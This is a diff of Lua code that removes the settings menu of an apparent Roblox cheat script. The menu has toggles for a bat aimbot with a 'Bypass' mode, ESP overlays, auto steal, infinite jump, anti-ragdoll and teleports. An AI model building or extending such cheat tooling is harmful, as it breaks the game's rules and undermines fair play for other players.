-    if VisualSetters.AutoBat then pcall(VisualSetters.AutoBat, on) end
-end)
-_G._VynxRefreshAimbotModeBtns = Vex.addDropdownRow(combatPage, "Aimbot Mode", {"Normal", "Bypass"},
-    function() return (_G._VezyBatAimbotMode == "old") and "Bypass" or "Normal" end,
-    function(v)
-        _G._VezyBatAimbotMode = (v == "Bypass") and "old" or "new"
-        if _G._VezyBatAimbotOn then
-            task.spawn(function()
-                if _G.VezyStopBatAimbot then pcall(_G.VezyStopBatAimbot) end
-                task.wait(0.05)
-                if _G.VezyStartBatAimbotDispatch then pcall(_G.VezyStartBatAimbotDispatch)
-                elseif _G.VezyStartBatAimbot then pcall(_G.VezyStartBatAimbot) end
-            end)
-        end
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end, { width = 90, panelWidth = 110 })
-addSlider(combatPage, "Aimbot Speed", "aimbotSpeed", 20, 80, tonumber(_G._VezyBatAimbotSpeed) or 58, function(v)
-    _G._VezyBatAimbotSpeed = v
-end)
-addSlider(combatPage, "Aimbot Lagger Speed", "aimbotLagger", 10, 60, tonumber(_G._VezyBatAimbotSpeedLagger) or 40, function(v)
-    _G._VezyBatAimbotSpeedLagger = v
-end)
-addToggle(combatPage, "Auto Swing", "autoSwing", false, nil, function(on)
-    autoSwingEnabled = on
-    _G._VezyAutoSwingEnabled = on
-    if VisualSetters.AutoSwing then pcall(VisualSetters.AutoSwing, on) end
-end)
-addToggle(combatPage, "Remove Cam Shake", "camShake", _G._VynxRemoveCamShake == true, nil, function(on)
-    _G._VynxRemoveCamShake = on
-    if VisualSetters.RemoveCamShake then pcall(VisualSetters.RemoveCamShake, on) end
-end)
-
-addSection(combatPage, "Counters")
-addToggle(combatPage, "Medusa Counter", "medusa", false, nil, function(on)
-    medusaCounterEnabled = on
-    if on then setupMedusaCounter(LocalPlayer.Character) else stopMedusaCounter() end
-    if VisualSetters.MedusaCounter then pcall(VisualSetters.MedusaCounter, on) end
-end)
-addToggle(combatPage, "Bat Counter", "batCounter", false, nil, function(on)
-    _G._VynxBatCounterActive = on
-    if on then if _G.VezyStartBatCounter then pcall(_G.VezyStartBatCounter) end
-    else if _G.VezyStopBatCounter then pcall(_G.VezyStopBatCounter) end end
-    if VisualSetters.BatCounter then pcall(VisualSetters.BatCounter, on) end
-end)
-addToggle(combatPage, "Body Lock", "bodyLock", _G._VynxBodyLockOn == true, nil, function(on)
-    _G._VynxBodyLockOn = on
-    if VisualSetters.BodyLock then pcall(VisualSetters.BodyLock, on) end
-end)
-addInput(combatPage, "Lock Range", "lockRange", tonumber(_G._VynxBodyLockRange) or 50, function(v)
-    _G._VynxBodyLockRange = v
-    _G._VezyRotateLockRange = v
-end)
-
-addSection(combatPage, "Movement")
-addToggle(combatPage, "Anti Ragdoll", "antiRagdoll", false, nil, function(on)
-    Enabled.AntiRagdoll = on
-    if on then startAntiRagdoll() else stopAntiRagdoll() end
-    if VisualSetters.AntiRagdoll then pcall(VisualSetters.AntiRagdoll, on) end
-end)
-_G._VynxRagdollMode = _G._VynxRagdollMode or "V1"
-_G._VynxRefreshRagdollMode = Vex.addDropdownRow(combatPage, "Ragdoll Mode", {"V1", "V2"},
-    function() return _G._VynxRagdollMode or "V1" end,
-    function(v)
-        _G._VynxRagdollMode = v
-        if Enabled.AntiRagdoll then pcall(startAntiRagdoll) end
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end, { width = 84, panelWidth = 110 })
-addToggle(combatPage, "Infinite Jump", "infJump", false, nil, function(on)
-    Enabled.InfiniteJump = on
-    if on then
-        startInfiniteJump()
-        if _G.VezyEnableInfJump then pcall(_G.VezyEnableInfJump) end
-    else
-        stopInfiniteJump()
-        if _G.VezyDisableInfJump then pcall(_G.VezyDisableInfJump) end
-    end
-end)
-_G._VezyRefreshJumpModeBtns = Vex.addDropdownRow(combatPage, "Jump Mode", {"Single", "Hold"},
-    function() return _G._VezyJumpMode or "Single" end,
-    function(v)
-        _G._VezyJumpMode = v
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end, { width = 84, panelWidth = 110 })
-addToggle(combatPage, "Mirror TP Down", "mirrorTP", _G._VynxMirrorTPDown ~= false, nil, function(on)
-    _G._VynxMirrorTPDown = on
-    if VisualSetters.MirrorTPDown then pcall(VisualSetters.MirrorTPDown, on) end
-end)
-
-if _G._VynxAnimPack == "None" or _G._VynxAnimPack == nil then _G._VynxAnimPack = "Off" end
-_G._VynxAnimPackList = {"Off", "Unwalk", "Try Hard", "Adidas Sports", "Adidas Community", "Adidas Aura", "Amazon Unboxed", "Astronaut", "Bubbly", "Cartoon", "Catwalk Glam", "Dancing Through Life", "Elder", "Knight", "Levitate", "Mage", "NFL", "Ninja", "No Boundaries", "Pirate", "Robot", "Rthro", "Stylish", "Superhero", "Toy", "Vampire", "Werewolf", "Wicked Popular", "Zombie"}
-_G._VynxRefreshAnimPack = Vex.addDropdownRow(combatPage, "Anim Pack", _G._VynxAnimPackList,
-    function() return _G._VynxAnimPack or "Off" end,
-    function(v)
-        _G._VynxAnimPack = v
-        if _G._RaVeApplySelectedAnimation then pcall(_G._RaVeApplySelectedAnimation, v) end
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end, { width = 120, panelWidth = 170 })
-
-addSection(combatPage, "Utilities")
-addToggle(combatPage, "TP Down", "tpDownBind", false, nil, function()
-    if _G._VynxRunTPDown then pcall(_G._VynxRunTPDown) end
-end)
-addToggle(combatPage, "Auto TP Down", "autoTPDown", _G._VynxAutoTPDownEnabled == true, nil, function(on)
-    _G._VynxAutoTPDownEnabled = on
-    if VisualSetters.AutoTPDown then pcall(VisualSetters.AutoTPDown, on) end
-end)
-addInput(combatPage, "TP Height Trigger", "tpHeight", tonumber(_G._VynxAutoTPDownHeightTrigger) or 20, function(v)
-    _G._VynxAutoTPDownHeightTrigger = v
-end)
-addToggle(combatPage, "Insta Reset", "instaReset", false, nil, function()
-    if _G.VynxDoInstaReset then pcall(_G.VynxDoInstaReset) end
-end)
-addToggle(combatPage, "Drop Brainrot", "dropBrainrot", false, nil, function()
-    if runDropBrainrot then pcall(runDropBrainrot) end
-end)
-_G._VynxRefreshDropType = Vex.addDropdownRow(combatPage, "Drop Type", {"Stand Drop", "Jump Drop"},
-    function() return _G._VynxDropType or "Jump Drop" end,
-    function(v)
-        _G._VynxDropType = v
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end, { width = 108, panelWidth = 130 })
-addToggle(combatPage, "Anti Die", "antiDie", _G._VynxAntiDie == true, nil, function(on)
-    _G._VynxAntiDie = on
-    if VisualSetters.AntiDie then pcall(VisualSetters.AntiDie, on) end
-end)
-addToggle(combatPage, "Anti Fling", "antiFling", _G._VynxAntiFling == true, nil, function(on)
-    _G._VynxAntiFling = on
-    if VisualSetters.AntiFling then pcall(VisualSetters.AntiFling, on) end
-end)
-addToggle(combatPage, "Safe Mode", "safeMode", _G._VynxSafeMode == true, nil, function(on)
-    _G._VynxSafeMode = on
-    if VisualSetters.SafeMode then pcall(VisualSetters.SafeMode, on) end
-end)
-addToggle(combatPage, "Kick Warning", "kickWarn", _G._VynxKickWarning == true, nil, function(on)
-    _G._VynxKickWarning = on
-    if VisualSetters.KickWarning then pcall(VisualSetters.KickWarning, on) end
-end)
-
--- STEAL
-addSection(stealPage, "Steal Configuration")
-addToggle(stealPage, "Auto Steal", "autoSteal", Enabled.AutoSteal, nil, function(on)
-    Enabled.AutoSteal = on
-    Settings.AutoStealEnabled = on
-    if on then
-        startAutoSteal()
-        if _G.CandyStartAutoSteal then pcall(_G.CandyStartAutoSteal) end
-    else
-        stopAutoSteal()
-        if _G.CandyStopAutoSteal then pcall(_G.CandyStopAutoSteal) end
-    end
-    if VisualSetters.AutoSteal then pcall(VisualSetters.AutoSteal, on) end
-end)
-addInput(stealPage, "Steal Radius", "stealRadius", tonumber(_G._VynxStealRadiusNormal) or 62, function(v)
-    v = math.clamp(v, 0.5, 500)
-    _G._VynxStealRadiusNormal = v
-    Settings.StealRadius = v
-    Values.STEAL_RADIUS = v
-    if _G.CandyNormalAutoStealSetRadius then pcall(_G.CandyNormalAutoStealSetRadius, v) end
-end)
-addInput(stealPage, "Semi Radius", "semiRadius", tonumber(_G._VynxStealRadiusSemi) or 8.7, function(v)
-    v = math.clamp(v, 0.5, 100)
-    _G._VynxStealRadiusSemi = v
-    if _G.CandySemiAutoStealSetRadius then pcall(_G.CandySemiAutoStealSetRadius, v) end
-end)
-_G._VynxRefreshAutoStealMode = Vex.addDropdownRow(stealPage, "Steal Mode", {"Normal", "Semi", "0.5 Grab"},
-    function()
-        local m = tostring(_G._VynxAutoStealMode)
-        if m == "Semi" then return "Semi" end
-        if m == "Grab" or m == "0.5 Grab" then return "0.5 Grab" end
-        return "Normal"
-    end,
-    function(v)
-        _G._VynxAutoStealMode = (v == "Semi") and "Semi" or ((v == "0.5 Grab") and "Grab" or "Normal")
-        if _G._VynxRefreshStealRadius then pcall(_G._VynxRefreshStealRadius) end
-        if Enabled.AutoSteal then pcall(startAutoSteal) end
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end, { width = 90, panelWidth = 110 })
-_G._VynxRefreshAutoGrabPause = Vex.addDropdownRow(stealPage, "Grab Pause", {"75%", "80%", "85%"},
-    function() return tostring(tonumber(_G._VynxAutoGrabPause) or 75) .. "%" end,
-    function(v)
-        _G._VynxAutoGrabPause = tonumber((tostring(v):gsub("%%", ""))) or 75
-        if Enabled.AutoSteal then pcall(startAutoSteal) end
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end, { width = 84, panelWidth = 110 })
-addToggle(stealPage, "Ragdoll Steal", "ragSteal", _G._VynxRagdollSteal == true, nil, function(on)
-    _G._VynxRagdollSteal = on
-    if VisualSetters.RagdollSteal then pcall(VisualSetters.RagdollSteal, on) end
-end)
-addToggle(stealPage, "Fastest Steal", "fastSteal", false, nil, function(on)
-    fastestStealEnabled = on
-    if VisualSetters.FastestSteal then pcall(VisualSetters.FastestSteal, on) end
-end)
-addToggle(stealPage, "Brainrot Return Left", "brLeft", false, nil, function(on)
-    brainrotReturnLeftEnabled = on
-    if VisualSetters.BrainrotL then pcall(VisualSetters.BrainrotL, on) end
-end)
-addToggle(stealPage, "Brainrot Return Right", "brRight", false, nil, function(on)
-    brainrotReturnRightEnabled = on
-    if VisualSetters.BrainrotR then pcall(VisualSetters.BrainrotR, on) end
-end)
-
--- VISUAL
-addSection(visualPage, "Performance")
-addToggle(visualPage, "Optimizer", "optimizer", false, nil, function(on)
-    Enabled.Optimizer = on
-    if on then enableOptimizer() else disableOptimizer() end
-    if VisualSetters.Optimizer then pcall(VisualSetters.Optimizer, on) end
-end)
-addToggle(visualPage, "Ultra Mode", "ultra", false, nil, function(on)
-    ultraModeEnabled = on
-    if on then enableUltraMode() else disableUltraMode() end
-end)
-addToggle(visualPage, "Remove Accessories", "removeAcc", false, nil, function(on)
-    Enabled.RemoveAccessories = on
-    if on then startRemoveAccessories() else stopRemoveAccessories() end
-end)
-addToggle(visualPage, "Shiny Graphics", "shiny", false, nil, function(on)
-    Enabled.ShinyGraphics = on
-end)
-addToggle(visualPage, "No Cam Collision", "noCamCol", false, nil, function(on)
-    noCamCollisionEnabled = on
-    if on then enableNoCameraCollision() else disableNoCameraCollision() end
-end)
--- Display mode (Default / FOV / Stretch) + the value row for the active mode
-do
-    _G._VezyDisplayMode = _G._VezyDisplayMode or "DEFAULT"
-    local DISPLAY_LABELS = { DEFAULT = "Default", FOV = "FOV", STRETCH = "Stretch" }
-    local DISPLAY_KEYS = { Default = "DEFAULT", FOV = "FOV", Stretch = "STRETCH" }
-    local fovRow, stretchRow
-    local refreshDisplay
-    local function syncDisplayRows()
-        local mode = _G._VezyDisplayMode
-        if fovRow then fovRow.Visible = (mode == "FOV") end
-        if stretchRow then stretchRow.Visible = (mode == "STRETCH") end
-    end
-    local function applyMode(mode)
-        _G._VezyDisplayMode = mode
-        stretchRezEnabled = (mode == "STRETCH")
-        if mode == "STRETCH" then
-            if _G._VynxEnableStretchRez then pcall(_G._VynxEnableStretchRez) end
-        else
-            if _G._VynxDisableStretchRez then pcall(_G._VynxDisableStretchRez) end
-        end
-        if mode == "FOV" then
-            if _G.VezyEnableFOV then pcall(_G.VezyEnableFOV) end
-        else
-            if _G.VezyDisableFOV then pcall(_G.VezyDisableFOV) end
-        end
-        syncDisplayRows()
-        if refreshDisplay then refreshDisplay() end
-        if _G.KRIXSaveNowInstant then pcall(_G.KRIXSaveNowInstant) end
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end
-    refreshDisplay = Vex.addDropdownRow(visualPage, "Display", {"Default", "FOV", "Stretch"},
-        function() return DISPLAY_LABELS[_G._VezyDisplayMode] or "Default" end,
-        function(v) applyMode(DISPLAY_KEYS[v] or "DEFAULT") end, { width = 96, panelWidth = 110 })
-    fovRow = addSlider(visualPage, "Normal FOV", "customFOV", 70, 120,
-        math.clamp(math.floor((tonumber(_G._VezyCustomFOV) or 120) + 0.5), 70, 120), function(v)
-        if _G.VezySetCustomFOV then pcall(_G.VezySetCustomFOV, v) else _G._VezyCustomFOV = v end
-        if _G._VezyDisplayMode == "FOV" and _G.VezyEnableFOV then pcall(_G.VezyEnableFOV) end
-    end)
-    _G._VynxStretchValue = math.clamp(tonumber(_G._VynxStretchValue) or 0.70, 0.3, 1.0)
-    stretchRow = addSlider(visualPage, "Stretch Rez %", "stretchVal", 30, 100,
-        math.floor(_G._VynxStretchValue * 100 + 0.5), function(v)
-        _G._VynxStretchValue = math.clamp(v / 100, 0.3, 1.0)
-        if _G._VezyDisplayMode == "STRETCH" and _G._VynxEnableStretchRez then pcall(_G._VynxEnableStretchRez) end
-    end)
-    syncDisplayRows()
-    _G._VezyRefreshDisplayMode = function()
-        syncDisplayRows()
-        refreshDisplay()
-    end
-    VisualSetters.StretchRez = function(on) applyMode(on and "STRETCH" or "DEFAULT") end
-    VisualSetters.CustomFOV = function(on) applyMode(on and "FOV" or "DEFAULT") end
-end
-
-addSection(visualPage, "ESP")
--- ESP master switch + multi-select type dropdown (same logic as the original GUI)
-do
-    _G._VynxAuraESP          = _G._VynxAuraESP or false
-    _G._VynxBoxedESP         = _G._VynxBoxedESP or false
-    _G._VynxShowTracker      = _G._VynxShowTracker or false
-    _G._VynxAvatarESP        = _G._VynxAvatarESP or false
-    _G._VynxRagdollCountdown = _G._VynxRagdollCountdown or false
-
-    local ESP_KINDS = { "Aura", "Box", "Tracer", "Avatar", "Timer" }
-    local ESP_BINDINGS = {
-        Aura   = { key = "_VynxAuraESP",          setter = "AuraESP" },
-        Box    = { key = "_VynxBoxedESP",         setter = "BoxedESP" },
-        Tracer = { key = "_VynxShowTracker",      setter = "ShowTracker" },
-        Avatar = { key = "_VynxAvatarESP",        setter = "AvatarESP" },
-        Timer  = { key = "_VynxRagdollCountdown", setter = "RagdollCountdown" },
-    }
-    local function espKindOn(kind)
-        local b = ESP_BINDINGS[kind]
-        return b ~= nil and _G[b.key] == true
-    end
-    local function setESPKind(kind, on)
-        local b = ESP_BINDINGS[kind]
-        if not b then return end
-        _G[b.key] = on and true or false
-        if kind == "Avatar" and _G._VexDuelsSetAvatarESP then
-            pcall(_G._VexDuelsSetAvatarESP, _G[b.key])
-        end
-        if kind == "Aura" and _G._AdaptESPSetEnabled then
-            pcall(_G._AdaptESPSetEnabled, _G[b.key])
-        end
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end
-    local function anyESPOn()
-        for _, kind in ipairs(ESP_KINDS) do
-            if espKindOn(kind) then return true end
-        end
-        return false
-    end
-    local espSel = {}
-    local function anySelected()
-        for _, kind in ipairs(ESP_KINDS) do
-            if espSel[kind] then return true end
-        end
-        return false
-    end
-    local function espSelSave()
-        local list = {}
-        for _, kind in ipairs(ESP_KINDS) do
-            if espSel[kind] then list[#list + 1] = kind end
-        end
-        _G._VynxESPSelection = table.concat(list, ",")
-    end
-    local function espSelLoad()
-        for _, kind in ipairs(ESP_KINDS) do espSel[kind] = nil end
-        local raw = _G._VynxESPSelection
-        if type(raw) == "string" and raw ~= "" then
-            for kind in string.gmatch(raw, "[^,]+") do
-                if ESP_BINDINGS[kind] then espSel[kind] = true end
-            end
-        elseif type(raw) ~= "string" then
-            for _, kind in ipairs(ESP_KINDS) do
-                if espKindOn(kind) then espSel[kind] = true end
-            end
-            espSelSave()
-        end
-    end
-    espSelLoad()
-    if _G._VynxESPOn == nil then _G._VynxESPOn = anyESPOn() end
-
-    local espFlip
-    local refreshESPOptions = function() end
-    local applyingESP = false
-    local function applyESP()
-        applyingESP = true
-        for _, kind in ipairs(ESP_KINDS) do
-            setESPKind(kind, _G._VynxESPOn and espSel[kind] or false)
-        end
-        applyingESP = false
-        espSelSave()
-        refreshESPOptions()
-    end
-
-    espFlip = addToggle(visualPage, "ESP", "espMain", _G._VynxESPOn == true, nil, function(on)
-        _G._VynxESPOn = on and true or false
-        if _G._VynxESPOn and not anySelected() then espSel.Aura = true end
-        applyESP()
-        if _G.KRIXSaveNowInstant then pcall(_G.KRIXSaveNowInstant) end
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end)
-    local function espSilent(on)
-        if Vex.silent and Vex.silent.espMain then Vex.silent.espMain(on == true) end
-    end
-    VisualSetters.ESPMain = espSilent
-
-    refreshESPOptions = Vex.addDropdownRow(visualPage, "ESP Type", ESP_KINDS,
-        function(kind) return espSel[kind] == true end,
-        function(kind)
-            espSel[kind] = (not espSel[kind]) or nil
-            if espSel[kind] and not _G._VynxESPOn then
-                _G._VynxESPOn = true
-                espSilent(true)
-            end
-            applyESP()
-            if _G.KRIXSaveNowInstant then pcall(_G.KRIXSaveNowInstant) end
-            if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-        end, { multi = true, width = 108, panelWidth = 130 })
-    _G._VynxRefreshESPKind = refreshESPOptions
-
-    for _, kind in ipairs(ESP_KINDS) do
-        local b = ESP_BINDINGS[kind]
-        VisualSetters[b.setter] = function(on)
-            if applyingESP then return end
-            if on ~= nil then
-                espSel[kind] = on and true or nil
-                if on then _G._VynxESPOn = true end
-                espSelSave()
-            end
-            refreshESPOptions()
-            espSilent(_G._VynxESPOn)
-        end
-    end
-    _G._VynxSyncESPRow = function()
-        espSelLoad()
-        if _G._VynxESPOn == nil then _G._VynxESPOn = anyESPOn() end
-        applyESP()
-        espSilent(_G._VynxESPOn)
-    end
-end
-
-addSection(visualPage, "Cosmetics")
-addButton(visualPage, "Open Skin Gallery", "OPEN", function()
-    if _G._KawatanOpenSkinGallery then pcall(_G._KawatanOpenSkinGallery) end
-end)
-addToggle(visualPage, "Custom Skin", "customSkin", _G._VynxCustomSkin == true, nil, function(on)
-    _G._VynxCustomSkin = on
-    if _G._VexDuelsSetCustomSkin then pcall(_G._VexDuelsSetCustomSkin, on) end
-end)
-addToggle(visualPage, "Headless", "headless", _G._VynxHeadless == true, nil, function(on)
-    _G._VynxHeadless = on
-    if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-end)
-_G._VezyCustomSkyMode = _G._VezyCustomSkyMode or "Off"
-_G._VezySkyThemeNames = {"Off", "Crimson", "Neon City", "Amethyst", "Golden Hour", "Frost Moon", "Rose Gold", "Abyss", "Matrix", "Candy", "Retro Sun", "Night", "Aurora", "Sunset", "Galaxy", "Cyber", "Sakura", "Pink Night", "Blood Moon", "Emerald Dawn", "Volcanic", "Arctic", "Midnight Ocean", "Vaporwave", "Toxic", "Solar Eclipse", "Hellscape", "Heaven", "Storm", "Sunrise", "Deep Space", "Lavender Dream", "Inferno", "Mint Sky"}
-_G._VezyRefreshSkyTheme = Vex.addDropdownRow(visualPage, "Custom Sky", _G._VezySkyThemeNames,
-    function() return _G._VezyCustomSkyMode or "Off" end,
-    function(v)
-        _G._VezyCustomSkyMode = v
-        if _G.VezyApplyCustomSky then pcall(_G.VezyApplyCustomSky, v) end
-        if _G.KRIXSaveNowInstant then pcall(_G.KRIXSaveNowInstant) end
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end, { width = 118, panelWidth = 160 })
-_G._VynxKorblox = _G._VynxKorblox or "Off"
-_G._VynxRefreshKorblox = Vex.addDropdownRow(visualPage, "Korblox", {"Off", "Left Leg", "Right Leg", "Both"},
-    function() return _G._VynxKorblox or "Off" end,
-    function(v)
-        _G._VynxKorblox = v
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end, { width = 100, panelWidth = 120 })
-_G._VlonEBodyType = _G._VlonEBodyType or "OFF"
-_G._VynxRefreshBodyType = Vex.addDropdownRow(visualPage, "Body Type", {"OFF", "WOMAN", "CLASSIC"},
-    function() return _G._VlonEBodyType or "OFF" end,
-    function(v)
-        _G._VlonEBodyType = v
-        if _G._VexDuelsSetBodyType then pcall(_G._VexDuelsSetBodyType, v) end
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end, { width = 96, panelWidth = 120 })
-
--- SYSTEM
-addSection(systemPage, "Appearance")
-_G._VexDuelsBgEffect = _G._VexDuelsBgEffect or "None"
-_G._VynxRefreshBgEffect = Vex.addDropdownRow(systemPage, "Background Effect",
-    {"None", "Particles", "Starfield", "Grid Scan", "Soft Waves", "Pulse Glow"},
-    function() return _G._VexDuelsBgEffect or "None" end,
-    function(v)
-        Vex.setBackgroundEffect(v)
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end, { width = 112, panelWidth = 140 })
-do
-    local names = {}
-    for _, p in ipairs(THEME_PRESETS) do names[#names + 1] = p.name end
-    _G._VynxRefreshThemePreset = Vex.addDropdownRow(systemPage, "Theme", names,
-        function() return _G._VexDuelsThemeName or "Default" end,
-        function(v)
-            applyThemePreset(v)
-            Vex.applyAccentColors()
-            if _G._VynxRefreshThemePreset then _G._VynxRefreshThemePreset() end
-            if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-        end, { width = 100, panelWidth = 130 })
-end
-
-addSection(systemPage, "Interface")
-addToggle(systemPage, "Lock UI Position", "uiLocked", _G._VynxUILocked == true, nil, function(state)
-    _G._VynxUILocked = state
-    if VisualSetters.LockUI then pcall(VisualSetters.LockUI, state) end
-end)
-addToggle(systemPage, "Clear Mode", "clearModeEnabled", true, nil, applyClearMode)
-addToggle(systemPage, "Window Blur", "blurEnabled", true, nil, function()
-    refreshBlur()
-end)
-addToggle(systemPage, "Show FPS / Ping", "showStats", true, nil, function(state)
-    statsLabel.Visible = state
-end)
-_G._VexDuelsUIScale  = tonumber(_G._VexDuelsUIScale) or rootScale.Scale
-_G._VexDuelsUIWidth  = tonumber(_G._VexDuelsUIWidth) or WINDOW_WIDTH
-_G._VexDuelsUIHeight = tonumber(_G._VexDuelsUIHeight) or WINDOW_HEIGHT
-addSlider(systemPage, "UI Size %", "uiScale", 50, 160, math.floor(_G._VexDuelsUIScale * 100 + 0.5), function(v)
-    _G._VexDuelsUIScale = v / 100
-    tween(rootScale, { Scale = _G._VexDuelsUIScale }, FAST)
-end, true)
-_G._VexDuelsUIWidth, _G._VexDuelsUIHeight = WINDOW_WIDTH, WINDOW_HEIGHT -- size is just the one slider now
-root.Size = UDim2.fromOffset(WINDOW_WIDTH, WINDOW_HEIGHT)
-rootScale.Scale = _G._VexDuelsUIScale
-createKeybind((function()
-    local _, c = addRow(systemPage, "Menu Keybind")
-    return c
-end)(), Keybinds.UIToggle, function()
-    setVisible(not Vex.visible)
-end, "UIToggle")
-
-_G._VexDuelsIntroSong = _G._VexDuelsIntroSong or "Song 2"
-_G._VynxRefreshIntroSong = Vex.addDropdownRow(systemPage, "Intro Song", {"Off", "Song 1", "Song 2", "Song 3", "Song 4", "Song 5", "Song 6", "Song 7", "Song 8", "Song 9", "Song 10", "Song 11", "Song 12", "Song 13", "Song 14", "Song 15", "Song 16"},
-    function() return _G._VexDuelsIntroSong or "Song 2" end,
-    function(v)
-        _G._VexDuelsIntroSong = v
-        _G._RaVeIntroSong = v
-        if _G._VexDuelsPlayIntroSong then pcall(_G._VexDuelsPlayIntroSong, v, true) end
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end, { width = 96, panelWidth = 120 })
-
-addSection(keysPage, "Keybinds")
-local function addKeybindRow(page, text, defaultKey, flipFn, bindKeyName)
-    local _, c = addRow(page, text)
-    createKeybind(c, defaultKey, function() if flipFn then flipFn() end end, bindKeyName)
-end
-addKeybindRow(keysPage, "Carry Mode",    Keybinds.SpeedToggle,  Vex.flips.carryMode,    "SpeedToggle")
-addKeybindRow(keysPage, "Lagger Mode",   Keybinds.LaggerToggle, Vex.flips.laggerMode,   "LaggerToggle")
-addKeybindRow(keysPage, "Custom Speed",  Keybinds.DesyncSpeed,  Vex.flips.customMode,   "DesyncSpeed")
-addKeybindRow(keysPage, "Bat Aimbot",    Keybinds.AutoBat,      Vex.flips.autoBat,      "AutoBat")
-addKeybindRow(keysPage, "Infinite Jump", Keybinds.InfiniteJump, Vex.flips.infJump,      "InfiniteJump")
-addKeybindRow(keysPage, "Drop Brainrot", Keybinds.DropBrainrot, Vex.flips.dropBrainrot, "DropBrainrot")
-
-addSection(systemPage, "Mobile")
-addSlider(systemPage, "Mobile Button Scale", "mobileScale", 70, 200, math.floor((_G._VynxMobileBtnScale or 1.2) * 100), function(v)
-    _G._VynxMobileBtnScale = v / 100
-    if _G._VynxApplyMobileBtnScale then pcall(_G._VynxApplyMobileBtnScale, _G._VynxMobileBtnScale) end
-    if _G._VynxRefreshMobileButtons then pcall(_G._VynxRefreshMobileButtons) end
-end)
-addButton(systemPage, "Reset Mobile Positions", "RESET", function()
-    if _G._VynxResetMobileBtnPos then pcall(_G._VynxResetMobileBtnPos) end
-    notify("Mobile positions reset")
-end)
-
-addSection(systemPage, "Tools")
-do
-    local B64 = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
-    local function b64Encode(data)
-        local out = {}
-        for i = 1, #data, 3 do
-            local a, b, c = string.byte(data, i, i + 2)
-            b = b or 0; c = c or 0
-            local n = a * 65536 + b * 256 + c
-            local c1 = math.floor(n / 262144) % 64 + 1
-            local c2 = math.floor(n / 4096) % 64 + 1
-            local c3 = math.floor(n / 64) % 64 + 1
-            local c4 = n % 64 + 1
-            out[#out + 1] = B64:sub(c1, c1) .. B64:sub(c2, c2)
-                .. (i + 1 <= #data and B64:sub(c3, c3) or "=")
-                .. (i + 2 <= #data and B64:sub(c4, c4) or "=")
-        end
-        return table.concat(out)
-    end
-    local function b64Decode(str)
-        str = str:gsub("[^A-Za-z0-9%+/=]", "")
-        local lookup = {}
-        for i = 1, 64 do lookup[B64:sub(i, i)] = i - 1 end
-        local out = {}
-        for i = 1, #str, 4 do
-            local c1, c2, c3, c4 = str:sub(i, i), str:sub(i + 1, i + 1), str:sub(i + 2, i + 2), str:sub(i + 3, i + 3)
-            local n1, n2 = lookup[c1], lookup[c2]
-            if not n1 or not n2 then break end
-            local n3, n4 = lookup[c3], lookup[c4]
-            local n = n1 * 262144 + n2 * 4096 + (n3 or 0) * 64 + (n4 or 0)
-            out[#out + 1] = string.char(math.floor(n / 65536) % 256)
-            if c3 ~= "=" and c3 ~= "" then out[#out + 1] = string.char(math.floor(n / 256) % 256) end
-            if c4 ~= "=" and c4 ~= "" then out[#out + 1] = string.char(n % 256) end
-        end
-        return table.concat(out)
-    end
-
-    local codeBox = addInput(systemPage, "Share Code", "shareCode", "", function() end)
-    codeBox.ClearTextOnFocus = false
-    codeBox.TextTruncate = Enum.TextTruncate.AtEnd
-    codeBox.Size = UDim2.fromOffset(150, 28)
-
-    addButton(systemPage, "Export Config", "EXPORT", function()
-        local ok, cfg = pcall(_G._VexDuelsCollectConfig)
-        if not ok or type(cfg) ~= "table" then notify("Export failed"); return end
-        local ok2, json = pcall(function() return HttpService:JSONEncode(cfg) end)
-        if not ok2 then notify("Export failed"); return end
-        local code = "vex-" .. b64Encode(json)
-        codeBox.Text = code
-        Vex.config.shareCode = code
-        if setclipboard then pcall(setclipboard, code); notify("Code copied to clipboard") else notify("Code ready - copy it below") end
-    end)
-
-    addButton(systemPage, "Import Config", "IMPORT", function()
-        local raw = tostring(codeBox.Text or "")
-        if raw:sub(1, 4) == "vex-" then raw = raw:sub(5) end
-        if raw == "" then notify("Paste a code first"); return end
-        local ok, json = pcall(b64Decode, raw)
-        if not ok or json == "" then notify("Bad code"); return end
-        local ok2, cfg = pcall(function() return HttpService:JSONDecode(json) end)
-        if not ok2 or type(cfg) ~= "table" then notify("Bad code"); return end
-        pcall(_G._VexDuelsApplyConfig, cfg)
-        if _G._VexDuelsRefreshVisuals then pcall(_G._VexDuelsRefreshVisuals) end
-        if _G.KRIXSaveNowInstant then pcall(_G.KRIXSaveNowInstant) end
-        notify("Config imported")
-    end)
-end
-
-addSection(systemPage, "Session")
-addButton(systemPage, "Unload Script", "UNLOAD", function()
-    Vex.unload()
-end)
-
--- register VisualSetters so saved configs / runtimes can update the switches silently
-do
-    local map = {
-        AutoBat = "autoBat", AutoSwing = "autoSwing", MedusaCounter = "medusa", BatCounter = "batCounter",
-        BodyLock = "bodyLock", NoCam = "noCamCol", UltraMode = "ultra", AntiDie = "antiDie",
-        AntiFling = "antiFling", SafeMode = "safeMode", MirrorTPDown = "mirrorTP", RemoveCamShake = "camShake",
-        Headless = "headless", AutoSpeed = "autoSpeed", RagdollSteal = "ragSteal", CustomSkin = "customSkin",
-        AutoTPDown = "autoTPDown", AntiRagdoll = "antiRagdoll", AutoSteal = "autoSteal", Optimizer = "optimizer",
